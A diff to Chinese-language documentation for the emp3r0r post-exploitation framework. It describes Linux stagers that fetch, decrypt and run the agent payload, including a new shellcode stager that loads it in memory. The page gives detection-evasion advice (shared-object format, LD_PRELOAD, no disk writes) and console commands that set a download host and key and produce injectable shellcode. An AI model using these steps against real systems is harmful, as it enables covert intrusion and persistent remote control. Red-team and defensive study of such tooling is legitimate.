@@ -1,8 +1,12 @@
 # Linux Stager
 
+emp3r0r 为 Linux 提供了两种类型的 stager：标准的 `stager` 模块和高级的 `shellcode_stager` 模块。
+
+## 标准 Stager (`stager`)
+
 Linux stager 是一个小型可执行文件或共享库，旨在下载并执行完整的 emp3r0r agent payload。它支持 AES 加密和压缩，以规避检测并确保安全投递。
 
-## 特性
+### 特性
 
 - **占用空间小**：下载和执行 agent 的代码极简。
 - **加密**：使用 AES-128-CTR 解密 payload。
@@ -11,23 +15,23 @@ Linux stager 是一个小型可执行文件或共享库，旨在下载并执行�
 - **格式**：可以构建为 ELF 可执行文件或共享对象 (`.so`)。
 - **隐蔽性**：**强烈推荐**使用 `.so` 格式以实现隐蔽性。它可以加载到现有进程中或通过 `LD_PRELOAD` 执行，与独立可执行文件相比，检测难度显著增加。
 
-## 配置
+### 配置
 
 stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
 
-### 选项
+#### 选项
 
-| 选项            | 描述                                             | 默认值  |
-| :-------------- | :----------------------------------------------- | :------ |
-| `BUILD_EXE`     | 构建为可执行文件 (`yes`) 或共享对象 (`no`)。     | `no`    |
-| `ARCH`          | 目标架构 (`amd64`, `386`, `arm`, `riscv64`)。    | `amd64` |
-| `DOWNLOAD_HOST` | 托管 payload 的 emp3r0r 监听器（或其反向代理）。 |         |
-| `DOWNLOAD_PORT` | HTTP 服务器的端口。                              | `8000`  |
-| `DOWNLOAD_PATH` | 服务器上 payload 的路径 (例如 `/agent`), 仅用于 HTTP。        | `/`     |
-| `DOWNLOAD_KEY`  | 用于加密 payload 的 AES 密钥。                   |         |
-| `LISTENER_TYPE` | 监听器协议类型: `HTTP`, `TCP`, 或 `UDP`。                         | `HTTP`  |
+| 选项            | 描述                                                   | 默认值  |
+| :-------------- | :----------------------------------------------------- | :------ |
+| `BUILD_EXE`     | 构建为可执行文件 (`yes`) 或共享对象 (`no`)。           | `no`    |
+| `ARCH`          | 目标架构 (`amd64`, `386`, `arm`, `riscv64`)。          | `amd64` |
+| `DOWNLOAD_HOST` | 托管 payload 的 emp3r0r 监听器（或其反向代理）。       |         |
+| `DOWNLOAD_PORT` | HTTP 服务器的端口。                                    | `8000`  |
+| `DOWNLOAD_PATH` | 服务器上 payload 的路径 (例如 `/agent`), 仅用于 HTTP。 | `/`     |
+| `DOWNLOAD_KEY`  | 用于加密 payload 的 AES 密钥。                         |         |
+| `LISTENER_TYPE` | 监听器协议类型: `HTTP`, `TCP`, 或 `UDP`。              | `HTTP`  |
 
-## 使用方法
+### 使用方法
 
 1.  **启动监听器**：用 emp3r0r 监听器提供加密的 agent payload（可以做反向代理，但 stager 无法从任意服务器下载）。
 2.  **配置 Stager**：
@@ -68,9 +72,48 @@ stager 通过 emp3r0r 控制台中的 `stager` 模块进行配置。
 
 这样，stager 内存解密并启动 agent，agent 在指示器确认前不会连 C2，提升隐蔽性。
 
+## Shellcode Stager (`shellcode_stager`)
+
+`shellcode_stager` 模块是一个高级 stager，它可以直接从内存加载 agent payload，类似于 Windows 上的 sRDI (Shellcode Reflective DLL Injection)。这种技术避免了将 agent 二进制文件写入磁盘，显著提高了隐蔽性。
+
+### 特性
+
+- **内存加载**：直接从内存加载 ELF 二进制文件。
+- **加密与压缩**：支持 payload 的 AES 加密和压缩。
+- **多种协议**：支持 HTTP、TCP 和 UDP 协议进行 payload 投递。
+
+### 配置
+
+在 emp3r0r 控制台中使用 `shellcode_stager` 模块。
+
+#### 选项
+
+| 选项            | 描述                                      | 默认值 |
+| :-------------- | :---------------------------------------- | :----- |
+| `LISTENER_TYPE` | 监听器协议类型: `HTTP`, `TCP`, 或 `UDP`。 | `HTTP` |
+| `DOWNLOAD_HOST` | 下载 payload 的主机。                     |        |
+| `DOWNLOAD_PORT` | 下载 payload 的端口。                     | `8000` |
+| `DOWNLOAD_PATH` | 下载 payload 的路径 (仅限 HTTP)。         | `/`    |
+| `DOWNLOAD_KEY`  | 解密 payload 的密钥。                     |        |
+
+### 使用方法
+
+1.  **启动监听器**：确保您的监听器正在运行并提供 payload 服务。
+2.  **配置 Stager**：
+    ```bash
+    use shellcode_stager
+    set LISTENER_TYPE HTTP
+    set DOWNLOAD_HOST 192.168.1.100
+    set DOWNLOAD_PORT 8080
+    set DOWNLOAD_PATH /agent.enc
+    set DOWNLOAD_KEY my_secret_key
+    run
+    ```
+3.  **部署**：该模块将生成一个 shellcode payload，您可以将其注入或在目标上执行。
+
 ## 手动编译
 
-您也可以从位于 `core/modules/stager/` 的源代码手动编译 stager。
+您也可以从位于 `core/modules/stager/` 和 `core/modules/shellcode_stager/` 的源代码手动编译 stager。
 
 ```bash
 cd core/modules/stager
